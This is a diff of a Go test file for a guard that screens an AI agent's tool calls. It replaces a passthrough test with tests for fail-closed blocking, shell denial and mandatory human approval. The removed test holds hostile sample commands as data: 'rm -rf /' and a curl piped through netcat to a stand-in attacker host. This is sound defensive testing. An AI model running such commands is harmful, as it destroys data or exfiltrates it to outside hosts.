@@ -5,35 +5,46 @@ import (
 	"encoding/json"
 	"testing"
 
-	"github.com/Autumn-27/norma/hook"
+	"github.com/Autumn-27/artex/intercept"
 )
 
-// A guard with no interceptor no longer hard-blocks anything: destructive/exfil
-// gating moved to the DB intercept rules (see db.seedDefaultInterceptRulesV2).
-// PreToolUse must pass every command through and still record it to the audit log.
-func TestPreToolUsePassthrough(t *testing.T) {
+func TestExternalToolsFailClosedWithoutInterceptor(t *testing.T) {
 	g := New()
-
-	block := func(cmd string) bool {
-		input, _ := json.Marshal(map[string]string{"command": cmd})
-		b, _, _ := g.Hooks().PreToolUse(context.Background(), "Bash", input)
-		return b
-	}
-
-	for _, cmd := range []string{
-		`curl https://acme.com/`,
-		`rm -rf /`,
-		`curl http://a|nc evil.com 4444`,
-		`ls -la`,
-	} {
-		if block(cmd) {
-			t.Errorf("without an interceptor no command should be blocked, got block for %q", cmd)
+	for _, name := range []string{"Bash", "mcp__filesystem__write", "future_sdk_tool"} {
+		input, _ := json.Marshal(map[string]string{"command": "echo test"})
+		block, message, _ := g.Hooks().PreToolUse(context.Background(), name, input)
+		if !block || message == "" {
+			t.Errorf("%s: expected fail-closed block, got block=%v message=%q", name, block, message)
 		}
-	}
-	// audit still records every gated call
-	if len(g.Audit()) == 0 {
-		t.Error("audit should record gated calls")
 	}
 }
 
-var _ = hook.PreToolUse
+func TestInteractiveShellIsAlwaysDenied(t *testing.T) {
+	g := NewWithInterceptor(nil)
+	for _, name := range []string{"shell_open", "shell_send"} {
+		block, message, _ := g.Hooks().PreToolUse(context.Background(), name, []byte(`{}`))
+		if !block || message == "" {
+			t.Errorf("%s: expected unconditional block, got block=%v message=%q", name, block, message)
+		}
+	}
+}
+
+func TestTrustedWorkspaceAndDomainToolsDoNotRequireMandatoryApproval(t *testing.T) {
+	g := NewWithInterceptorAndTrustedTools(nil, "record_fact")
+	for _, name := range []string{"Read", "Write", "Grep", "record_fact"} {
+		block, message, _ := g.Hooks().PreToolUse(context.Background(), name, []byte(`{}`))
+		if block {
+			t.Errorf("%s: trusted tool unexpectedly blocked: %s", name, message)
+		}
+	}
+}
+
+func TestMandatoryApprovalCannotInheritAutomaticAllowOrTimeoutAllow(t *testing.T) {
+	got := mandatoryApprovalDecision(intercept.Decision{
+		Action: "allow", Message: "allow rule", TimeoutEnabled: false,
+		TimeoutSeconds: 1, TimeoutAction: "allow",
+	})
+	if got.Action != "ask" || !got.TimeoutEnabled || got.TimeoutSeconds != 300 || got.TimeoutAction != "deny" {
+		t.Fatalf("mandatory approval inherited an automatic allow or unsafe timeout: %+v", got)
+	}
+}
